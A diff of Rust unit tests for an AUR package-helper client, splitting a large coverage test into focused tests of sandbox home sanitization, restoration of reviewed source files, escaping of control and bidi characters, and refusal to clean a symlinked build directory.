-                .expect("ok lifecycle"),
-            package: "cov-ok".to_owned(),
-            requested_outputs: vec!["cov-ok".to_owned()],
-            reviewed_digest: ReviewedSource::capture(&ok_dir).expect("capture ok"),
-        };
-        let _ = build_client
-            .install_authorized_package_outputs(ok_auth, None)
-            .await;
-
-        let dep_target = AurTarget {
-            name: "demo".to_owned(),
-            relations: vec!["demo>=1.0".to_owned()],
-        };
-        let mut in_flight = AHashSet::new();
-        AurClient::warn_partial_source_prefetch("cov-demo", 0, 1);
-        AurClient::warn_partial_source_prefetch("cov-demo", 1, 0);
-
-        // Exercise authorize_package_outputs_from end-to-end against a local bare repo,
-        // covering clone, refresh, unattended review_pkgbuild refusal, and review_pkgbuild=false.
+        let dir = tempfile::Builder::new()
+            .permissions(std::fs::Permissions::from_mode(0o700))
+            .tempdir()
+            .expect("private dir");
         let remotes_root = dir.path().join("aur-remotes");
         let bare_repo = remotes_root.join("cov-review.git");
         let seed_repo = dir.path().join("cov-review-seed");
@@ -14236,6 +13384,12 @@ mod update_error_tests {
         };
         assert!(
             review_client
+                .install_package_outputs("invalid name!", &[])
+                .await
+                .is_err()
+        );
+        assert!(
+            review_client
                 .authorize_package_outputs_from(
                     "cov-missing",
                     &["cov-missing".to_owned()],
@@ -14250,7 +13404,6 @@ mod update_error_tests {
             .expect_err("unattended review_pkgbuild must fail");
         let msg = review_err.to_string();
         assert!(msg.contains("interactive terminal") || msg.contains("root"));
-        // Also cover refresh_checkout_from failure on a pre-existing checkout with a missing remote.
         std::fs::create_dir_all(review_client.build_dir.join("cov-missing-refresh"))
             .expect("mkdir missing refresh");
         assert!(
@@ -14286,8 +13439,10 @@ mod update_error_tests {
             .authorize_package_outputs_from("cov-review", &["cov-review".to_owned()], &remotes_base)
             .await;
         assert_eq!(noreview_res.is_ok(), !crate::core::is_root());
+    }
 
-        // Cover sandbox home sanitization and Linux seccomp BPF filter construction.
+    #[test]
+    fn sandbox_home_sanitization_and_seccomp_filters() {
         assert_eq!(
             sanitize_sandbox_home(Some(PathBuf::from("/usr")), "alice"),
             PathBuf::from("/home/alice")
@@ -14319,31 +13474,85 @@ mod update_error_tests {
                     .is_none()
             );
         }
+    }
 
-        AurClient::install_aur_dependencies_with(
-            &archive,
-            "parent",
-            vec![dep_target],
-            &mut in_flight,
-            |archive_path, _, _| {
-                let archive_path = archive_path.clone();
-                async move {
-                    Ok(BuiltPackages {
-                        archives: vec![
-                            AuthorizedArchive::from_snapshot(
-                                ArchiveSnapshot::capture(&archive_path).expect("snapshot"),
-                            )
-                            .expect("authorize"),
-                        ],
-                        profile: AurSecurityProfile::Standard,
-                        requested_outputs: BTreeSet::from(["demo".to_owned()]),
-                    })
-                }
-                .boxed()
-            },
-            |_, _| async { Ok(()) }.boxed(),
-        )
-        .await
-        .expect("install_aur_dependencies_with");
+    #[tokio::test]
+    async fn reviewed_source_restore_recreates_deleted_file_with_captured_mode() -> Result<()> {
+        use std::os::unix::fs::PermissionsExt;
+
+        let dir = tempfile::tempdir()?;
+        std::fs::write(dir.path().join("PKGBUILD"), b"pkgname=demo\npkgver=1\n")?;
+        std::fs::write(
+            dir.path().join(".SRCINFO"),
+            b"pkgbase = demo\n\tpkgver = 1\n\tpkgrel = 1\npkgname = demo\n",
+        )?;
+        let helper = dir.path().join("helper.sh");
+        std::fs::write(&helper, b"#!/bin/sh\necho ok\n")?;
+        std::fs::set_permissions(&helper, std::fs::Permissions::from_mode(0o755))?;
+
+        let reviewed = ReviewedSource::capture_async(dir.path()).await?;
+        // Simulate a build deleting a reviewed executable helper.
+        std::fs::remove_file(&helper)?;
+        assert!(reviewed.verify_async(dir.path()).await.is_err());
+
+        reviewed.restore_reviewed_files_async(dir.path()).await?;
+        assert_eq!(
+            std::fs::symlink_metadata(&helper)?.permissions().mode() & 0o777,
+            0o755
+        );
+        reviewed.verify_async(dir.path()).await?;
+
+        // Simulate a build altering permissions without changing file contents.
+        std::fs::set_permissions(&helper, std::fs::Permissions::from_mode(0o600))?;
+        assert!(reviewed.verify_async(dir.path()).await.is_err());
+        reviewed.restore_reviewed_files_async(dir.path()).await?;
+        assert_eq!(
+            std::fs::symlink_metadata(&helper)?.permissions().mode() & 0o777,
+            0o755
+        );
+        reviewed.verify_async(dir.path()).await?;
+        Ok(())
+    }
+
+    #[test]
+    fn escape_review_text_preserves_tabs_and_escapes_control_and_bidi() {
+        let input = "line1\n\tindented\x1b[31m\u{202e}rtl";
+        let escaped = escape_review_text(input);
+        assert!(escaped.contains("\n\tindented"));
+        assert!(!escaped.contains('\x1b'));
+        assert!(!escaped.contains('\u{202e}'));
+        assert!(escaped.contains("\\u{1b}"));
+        assert!(escaped.contains("\\u{202e}"));
+    }
+
+    #[test]
+    #[serial_test::serial]
+    fn clean_all_rejects_symlink_build_dir_and_clears_paired_build_cache() -> Result<()> {
+        let dir = tempfile::tempdir()?;
+        let real_target = dir.path().join("real-target");
+        std::fs::create_dir(&real_target)?;
+        std::fs::write(real_target.join("keep.txt"), b"keep")?;
+
+        let symlink_build_dir = dir.path().join("symlink-aur");
+        std::os::unix::fs::symlink(&real_target, &symlink_build_dir)?;
+        let symlink_client = AurClient::test_client_in(symlink_build_dir, false);
+        let err = symlink_client
+            .clean_all()
+            .expect_err("clean_all must reject a symlinked build_dir");
+        assert!(err.to_string().contains("not a real directory"), "{err:#}");
+        assert!(real_target.join("keep.txt").exists());
+
+        let real_build_dir = dir.path().join("real-aur");
+        std::fs::create_dir(&real_build_dir)?;
+        let cache = PAIRED_BUILD_CACHE.get_or_init(|| Mutex::new(HashSet::new()));
+        cache.lock().expect("lock").insert("stale-key".to_owned());
+
+        let real_client = AurClient::test_client_in(real_build_dir, false);
+        real_client.clean_all()?;
+        assert!(
+            cache.lock().expect("lock").is_empty(),
+            "clean_all must clear PAIRED_BUILD_CACHE"
+        );
+        Ok(())
     }
 }
